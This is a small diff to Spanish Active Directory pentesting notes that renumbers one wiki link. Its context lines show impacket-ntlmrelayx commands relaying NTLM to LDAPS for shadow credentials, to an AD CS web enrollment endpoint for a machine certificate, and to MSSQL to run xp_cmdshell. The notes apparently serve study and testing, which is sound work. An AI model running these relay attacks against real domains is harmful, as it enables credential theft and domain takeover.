@@ -74,7 +74,7 @@ $ impacket-ntlmrelayx -t ldaps://172.16.5.5 --shadow-credentials --no-dump # msD
 ```shell-session
 $ impacket-ntlmrelayx -t http://ca01/certsrv/certfnsh.asp -smb2support --adcs --template Machine
 ```
-El detalle del canje del certificado y las contramedidas (EPA) están en [[40 - Escalada por la CA y sus endpoints (ESC6, ESC7, ESC8, ESC11)|ESC8]] y el uso del cert en [[15 - Pass the Certificate]].
+El detalle del canje del certificado y las contramedidas (EPA) están en [[40 - Escalada por la CA y sus endpoints (ESC6, ESC7, ESC8, ESC11)|ESC8]] y el uso del cert en [[17 - Pass the Certificate]].
 
 **A MSSQL** — ejecución como el *login* relayado (`-t mssql://host -q 'exec xp_cmdshell ...'`); ver [[51 - MSSQL en Active Directory]].
 
